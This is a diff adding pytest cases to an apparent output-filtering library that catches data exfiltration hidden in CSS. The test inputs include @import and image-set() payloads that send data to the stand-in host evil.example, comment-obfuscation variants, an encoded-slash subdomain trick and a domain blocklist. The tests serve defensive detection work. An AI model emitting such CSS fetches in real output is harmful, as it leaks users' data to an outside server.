@@ -117,3 +117,54 @@ def test_backslash_escaped_scheme_is_dangerous(text: str) -> None:
     assert v.check(text)
     assert not v.check(v.sanitize(text))
     assert not OutputGuard.default().process(text).allowed
+
+
+# A "/*" before the @import (prose, a string, another rule) is not a comment that hides it:
+# comments are skipped from the keyword on, as the CSS tokenizer does inside the style sheet.
+# A comment's quote or ";" does not move image-set() string boundaries either.
+@pytest.mark.parametrize(
+    "text",
+    [
+        'Use src/* here. <style>@import/**/"//evil.example/?d=S";</style>',
+        '/* <style>@import/**/"//evil.example/?d=S";</style>',
+        '<style>@import "/*";@import/**/"//evil.example/?d=S";</style>',
+        '<style>@x "/*";@import/**/"//evil.example/?d=S";</style>',
+        '<style>@import/* @import */"//evil.example/?d=S";</style>',
+        '<style>body{background:image-set(/*"*/ "//evil.example/?d=S" 1x)}</style>',
+        '<style>body{background:image-set(/*;*/ "//evil.example/?d=S" 1x)}</style>',
+    ],
+)
+def test_earlier_css_comment_does_not_hide_fetch(text: str) -> None:
+    result = OutputGuard.default().process(text)
+    assert any("evil.example" in v.message for v in result.violations), result.violations
+    assert "evil.example" not in result.text
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        "<style>" + "@import/*" * 20000 + "*/" + "/**/" * 20000 + '"x"',
+        "<style>" + "image-set(/*" * 20000,
+    ],
+)
+def test_css_comment_scans_stay_linear(text: str) -> None:
+    ExfilLinkValidator().check(text)
+
+
+def test_reference_cut_host_is_not_flagged() -> None:
+    # Read raw, "https://ok.com&#47;a.png" has host "ok.com&", which reaches no server.
+    assert not ExfilLinkValidator(["ok.com"]).check('<img src="https://ok.com&#47;a.png">')
+    blocklist = BlocklistLinkValidator(Blocklist.from_entries(domains=["evil.example"]))
+    assert not blocklist.check('<img src="https://good.example&#47;a.png">')
+    # "&" inside a host is kept: in a <style> element this goes to a subdomain of evil.example.
+    found = ExfilLinkValidator(["ok.com"]).check(
+        "<style>a{b:url(https://ok.com&sol;.evil.example/x)}</style>"
+    )
+    assert found and "evil.example" in found[0].message
+
+
+def test_blocklist_reports_unreadable_host_as_such() -> None:
+    blocklist = BlocklistLinkValidator(Blocklist.from_entries(domains=["evil.example"]))
+    assert [v.message for v in blocklist.check("![x](https://[bad/x.png)")] == [
+        "URL with unreadable host"
+    ]
